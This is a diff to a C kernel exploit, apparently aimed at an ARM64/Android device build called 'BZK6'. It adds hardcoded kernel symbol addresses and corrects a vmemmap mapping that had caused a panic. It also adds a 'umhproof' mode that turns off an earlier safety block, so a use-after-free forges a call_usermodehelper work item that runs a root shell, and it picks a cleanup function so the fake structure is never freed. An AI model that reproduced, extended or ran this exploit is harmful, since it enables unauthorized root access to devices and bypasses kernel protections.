@@ -118,6 +118,11 @@
  */
 #define SYSTEM_UNBOUND_WQ_STATIC 0xffffffc081bdf250ULL
 #define UMH_EXEC_WORK_STATIC 0xffffffc08061d9d0ULL
+/* call_usermodehelper_exec_work invokes cleanup if set, otherwise kfree(info).
+ * The fake subprocess_info is a pinned user page and must never reach kfree.
+ * BZK6 umh_keys_cleanup has the matching CFI type and calls key_put(data);
+ * info->data remains NULL, and key_put(NULL) returns immediately. */
+#define UMH_NOFREE_CLEANUP_STATIC 0xffffffc080a920a8ULL
 #define LINUX_BANNER_STATIC 0xffffffc0817658a8ULL
 #define KIMAGE_VADDR_STATIC 0xffffffc081bdb000ULL
 #define KIMAGE_VOFFSET_STATIC 0xffffffc081bdb008ULL
@@ -135,7 +140,11 @@
 #define ANON_PIPE_BUF_OPS_STATIC 0xffffffc08152bb08ULL
 #define PIPE_INFO_SITE_STATIC 0xffffffc0803f5b48ULL
 #define PIPE_BUFS_SITE_STATIC 0xffffffc0803f5bc0ULL
-#define VMEMMAP_BASE 0xfffffffe00000000ULL
+/* BZK6 copy_page_to_iter maps struct page through
+ * 0x00ffffd000000000 + (page << 6), then applies the 0xff address tag.
+ * The old 0xfffffffe00000000 base mapped PFN 0x9af548 to an unmapped
+ * 0xffffff592f548000 and caused a pipe_read kernel panic. */
+#define VMEMMAP_BASE 0xfffffffec0000000ULL
 #define MEMSTART_ADDR 0x80000000ULL
 #define LINEAR_MAP_BASE 0xffffff7f80000000ULL
 #define STRUCT_PAGE_SIZE 0x40ULL
@@ -222,6 +231,10 @@ _Static_assert(__builtin_offsetof(struct umh_subprocess_info, envp) == 0x38,
                "subprocess_info.envp mismatch");
 _Static_assert(__builtin_offsetof(struct umh_subprocess_info, wait) == 0x40,
                "subprocess_info.wait mismatch");
+_Static_assert(__builtin_offsetof(struct umh_subprocess_info, cleanup) == 0x50,
+               "subprocess_info.cleanup mismatch");
+_Static_assert(__builtin_offsetof(struct umh_subprocess_info, data) == 0x58,
+               "subprocess_info.data mismatch");
 _Static_assert(ROOT_UMH_WORK_OFF + sizeof(struct umh_subprocess_info) <=
                    ROOT_UMH_DATA_OFF,
                "work and helper data overlap");
@@ -3468,6 +3481,7 @@ int main(int argc, char **argv)
     int pipeleak_mode = 0, piperead_mode = 0, ipctest_mode = 0;
     int readwq_mode = 0, readaddr_mode = 0, pipewrite_mode = 0;
     int umhpipe_mode = 0;
+    int umhproof_mode = 0;
 
     setvbuf(stdout, NULL, _IONBF, 0);
     signal(SIGPIPE, SIG_IGN);
@@ -3508,6 +3522,11 @@ int main(int argc, char **argv)
         umhpipe_mode = 1;
         g_umh_dry = 1;
     }
+    if (argc > 1 && !strcmp(argv[1], "umhproof"))
+    {
+        umhpipe_mode = 1;
+        umhproof_mode = 1;
+    }
     if (argc > 2 && !strcmp(argv[1], "readaddr"))
     {
         readaddr_mode = 1;
@@ -3524,9 +3543,34 @@ int main(int argc, char **argv)
         g_fake_stage = 1;
     }
 
-    /* The only permitted BZK6 UAF mode rewrites its own pipe pointer to
-     * discover the workqueue. Root helper insertion remains blocked. */
-    if (umhpipe_mode && !g_umh_dry)
+    /* Verify the Image-derived page-to-virtual conversion before any pipe
+     * experiment. This is arithmetic only and does not access the kernel. */
+    {
+        const unsigned long long pfn = 0x9af548ULL;
+        const unsigned long long page = VMEMMAP_BASE +
+            (pfn - (MEMSTART_ADDR >> 12)) * STRUCT_PAGE_SIZE;
+        const unsigned long long mapped =
+            ((0x00ffffd000000000ULL + (page << 6)) &
+             0x00fffffffffff000ULL) | 0xff00000000000000ULL;
+        const unsigned long long expected = LINEAR_MAP_BASE + (pfn << 12);
+
+        if (mapped != expected)
+        {
+            logf("[-] BZK6 page mapping mismatch: %#llx != %#llx\n",
+                 mapped, expected);
+            return 78;
+        }
+        if (argc > 1 && !strcmp(argv[1], "mapcheck"))
+        {
+            logf("[+] BZK6 page mapping: pfn=%#llx page=%#llx "
+                 "virtual=%#llx\n", pfn, page, mapped);
+            return 0;
+        }
+    }
+
+    /* Keep direct KSU installation blocked. The isolated umhproof mode
+     * invokes only a root proof shell and does not load a backend. */
+    if (umhpipe_mode && !g_umh_dry && !umhproof_mode)
     {
         logf("[-] BZK6 root workqueue execution is not ready\n");
         return 78;
@@ -4149,6 +4193,8 @@ int main(int argc, char **argv)
                                                  argv);
                 w[7] = data + __builtin_offsetof(struct umh_kernel_data,
                                                  envp);
+                w[10] = UMH_NOFREE_CLEANUP_STATIC + g_slide;
+                w[11] = 0; /* umh_keys_cleanup -> key_put(NULL) */
                 p = (unsigned long long *)((unsigned char *)mark +
                                            ROOT_UMH_PWQ_OFF);
                 memset(p, 0, 0x200);
